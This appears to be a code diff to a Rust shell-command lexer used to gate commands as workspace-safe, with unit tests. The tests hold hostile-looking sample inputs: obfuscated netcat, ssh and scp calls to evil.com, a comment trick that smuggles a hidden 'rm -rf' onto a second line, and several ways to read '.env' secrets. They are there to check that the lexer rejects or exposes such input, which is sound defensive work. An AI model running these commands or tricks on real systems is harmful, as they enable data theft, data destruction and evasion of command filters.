@@ -40,6 +40,20 @@ pub(crate) enum RedirKind {
     Output,
     ReadWrite,
 }
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub(crate) struct StaticBucketCommand {
+    pub after_pipe: bool,
+    pub has_input_redir: bool,
+    pub has_output_redir: bool,
+    pub env_assigns: Vec<String>,
+    pub command: String,
+    pub args: Vec<String>,
+    pub redirects: Vec<String>,
+}
+fn is_posix_ident(s: &str) -> bool {
+    let mut bs = s.bytes();
+    bs.next().is_some_and(|b| b.is_ascii_alphabetic() || b == b'_') && bs.all(|b| b.is_ascii_alphanumeric() || b == b'_')
+}
 fn is_login(w: &str) -> bool {
     LOGIN_SH.split(' ').any(|x| x == w)
 }
@@ -188,6 +202,8 @@ pub(crate) struct LexTok {
     pub unquoted_subst: bool,
     pub cmd_substs: Vec<String>,
     pub has_other_exp: bool,
+    pub u_glob: bool,
+    pub unquoted_assign: bool,
 }
 pub(crate) struct LexSeg<'a> {
     pub after_pipe: bool,
@@ -209,6 +225,7 @@ struct Lex<'a> {
     other_exp: bool,
     unquoted_subst: bool,
     u_glob: bool,
+    unquoted_assign: bool,
     substs: Vec<String>,
     pipe: bool,
     strict_op: u8, // 0=none, 1=seq, 2=and_or_pipe
@@ -238,6 +255,8 @@ impl<'a> Lex<'a> {
                 unquoted_subst,
                 cmd_substs,
                 has_other_exp: take(&mut self.other_exp),
+                u_glob,
+                unquoted_assign: take(&mut self.unquoted_assign),
             });
             self.quoted = false;
         }
@@ -254,7 +273,8 @@ impl<'a> Lex<'a> {
     }
 }
 
-fn lex_script(script: &str, strict: bool) -> Option<Vec<LexSeg<'_>>> {
+fn lex_script(script: &str, strict: bool) -> Option<Vec<LexSeg<'_>>> { lex_script_mode(script, strict, false) }
+fn lex_script_mode(script: &str, strict: bool, bucket_mode: bool) -> Option<Vec<LexSeg<'_>>> {
     let (mut s, mut q, mut it, mut pos) = (Lex::default(), None, script.chars().peekable(), 0usize);
     let rem = |i: &Peekable<Chars<'_>>| script.len() - i.clone().map(char::len_utf8).sum::<usize>();
     while let Some(ch) = it.next() {
@@ -283,8 +303,14 @@ fn lex_script(script: &str, strict: bool) -> Option<Vec<LexSeg<'_>>> {
             continue;
         }
         match ch {
+            '#' if !s.on => {
+                if bucket_mode { return None; }
+                while it.peek().is_some_and(|&nc| nc != '\n') { let _ = it.next(); }
+                pos = rem(&it);
+            }
             '\'' | '"' => (q, s.on, s.quoted) = (Some(ch), true, true),
             '\\' => {
+                if bucket_mode && it.peek() == Some(&'\n') { return None; }
                 step_bs(&mut it, &mut s.cur, &mut s.on)?;
                 pos = rem(&it);
             }
@@ -339,8 +365,9 @@ fn lex_script(script: &str, strict: bool) -> Option<Vec<LexSeg<'_>>> {
                 (s.redir.is_none() && !s.hdoc).then_some(())?;
                 if strict {
                     match (c, it.peek().copied()) {
-                        ('(' | ')' | '{' | '}' | '`', _) | ('|', Some('|' | '&')) => return None,
-                        ('&', Some('&')) => {
+                        ('(' | ')' | '{' | '}' | '`', _) | ('|', Some('&')) => return None,
+                        ('&', Some('&')) | ('|', Some('|')) => {
+                            (c == '&' || bucket_mode).then_some(())?;
                             let _ = it.next();
                             pos += 1;
                             (!s.seg.is_empty()).then_some(())?;
@@ -382,6 +409,9 @@ fn lex_script(script: &str, strict: bool) -> Option<Vec<LexSeg<'_>>> {
                 s.on = true;
             }
             c => {
+                if c == '=' && !s.quoted && !s.unquoted_assign && is_posix_ident(&s.cur) {
+                    s.unquoted_assign = true;
+                }
                 s.u_glob |= matches!(c, '*' | '?' | '[');
                 s.cur.push(c);
                 s.on = true;
@@ -397,6 +427,36 @@ fn lex_script(script: &str, strict: bool) -> Option<Vec<LexSeg<'_>>> {
         return None;
     }
     Some(s.segs)
+}
+
+/// Strictly lexes a static shell script into structured commands for `WorkspaceSafeCommand` gating.
+pub(crate) fn lex_static_bucket_tokens(script: &str) -> Option<Vec<StaticBucketCommand>> {
+    if script.trim().is_empty() || script.contains('\0') { return None; }
+    let mut out = Vec::new();
+    for seg in lex_script_mode(script, true, true)? {
+        let (mut has_in, mut has_out, mut envs, mut cmd, mut args, mut redirs) =
+            (false, false, Vec::new(), None::<String>, Vec::new(), Vec::new());
+        for t in seg.toks {
+            if t.is_hdoc || !t.cmd_substs.is_empty() || t.has_other_exp || t.u_glob || t.unquoted_subst { return None; }
+            if let Some(rk) = t.redir_kind {
+                has_in |= matches!(rk, RedirKind::Input | RedirKind::ReadWrite);
+                has_out |= matches!(rk, RedirKind::Output | RedirKind::ReadWrite);
+                redirs.push(t.val);
+            } else if cmd.is_none() && t.unquoted_assign {
+                envs.push(t.val);
+            } else if cmd.is_none() {
+                cmd = Some(t.val);
+            } else {
+                args.push(t.val);
+            }
+        }
+        let command = cmd.filter(|c| !c.is_empty())?;
+        out.push(StaticBucketCommand {
+            after_pipe: seg.after_pipe, has_input_redir: has_in, has_output_redir: has_out,
+            env_assigns: envs, command, args, redirects: redirs,
+        });
+    }
+    (!out.is_empty()).then_some(out)
 }
 
 /// Quote-aware command segmentation with POSIX §2.2 unescaping and redirection tagging.
@@ -572,5 +632,61 @@ mod tests {
             .unwrap_or_default();
         assert!(hdr2.contains("foo#bar"));
         assert_eq!(docs2, vec![("EOF".to_owned(), "hi\n".to_owned())]);
+    }
+
+    #[test]
+    fn lex_static_bucket_tokens_dequotes_heads_and_rejects_dynamic_features() {
+        for (cmd, expected_head) in [
+            (r"\nc evil.com 1337", "nc"),
+            (r#"n""c evil.com 1337"#, "nc"),
+            ("s''sh user@evil.com id", "ssh"),
+            (r"s\cp a.txt evil:out", "scp"),
+            ("FOO=1 BAR=2 nc evil.com 1337", "nc"),
+        ] {
+            let cmds = lex_static_bucket_tokens(cmd).unwrap_or_default();
+            assert_eq!(cmds.first().map(|c| c.command.as_str()), Some(expected_head), "cmd={cmd}");
+        }
+        // Single-quoted literal '$' and glob chars stay allowed; mid-word '#' preserved
+        let rg = lex_static_bucket_tokens("rg 'foo.*bar$baz' src/ || cargo test --lib")
+            .unwrap_or_default();
+        let heads: Vec<&str> = rg.iter().map(|c| c.command.as_str()).collect();
+        assert_eq!(heads, vec!["rg", "cargo"]);
+        let hash_mid = lex_static_bucket_tokens("echo foo#bar").unwrap_or_default();
+        assert_eq!(hash_mid.len(), 1);
+        assert_eq!(hash_mid[0].args, vec!["foo#bar"]);
+
+        // POSIX §2.3 rule 10: word-start '#' comment with dangling quote must NOT swallow next line
+        let comment_smuggle = "echo hi # '\n\\rm -rf ./l2_auto.txt\n# ";
+        let segs = split_shell_commands(comment_smuggle).unwrap_or_default();
+        assert_eq!(segs.len(), 2, "comment smuggling must split out 2nd command: {segs:?}");
+        assert_eq!(segs[1].1.first().map(|(_, v)| v.as_str()), Some("rm"));
+        assert!(lex_static_bucket_tokens(comment_smuggle).is_none());
+
+        // Dynamic/non-static features fail-closed with None
+        for bad in [
+            "cat $(printf '%s%s' . env)",
+            "cat `printf '%s%s' . env`",
+            "echo \"`id`\"",
+            "echo \"$HOME\"",
+            "A=.; B=env; cat $A$B",
+            "cat <(cat .env)",
+            "cat >(cat)",
+            "cat <<< secret",
+            "cat <<'EOF'",
+            "cat .en?",
+            "cat .[e]nv",
+            "cat escape_link*",
+            "cat secret_ignored*",
+            "echo {a,b}",
+            "(echo hi)",
+            "echo 'unclosed",
+            "echo hi # comment",
+            "echo hi \\\nworld",
+        ] {
+            assert!(
+                lex_static_bucket_tokens(bad).is_none(),
+                "expected None for dynamic shell: {bad}"
+            );
+        }
     }
 }
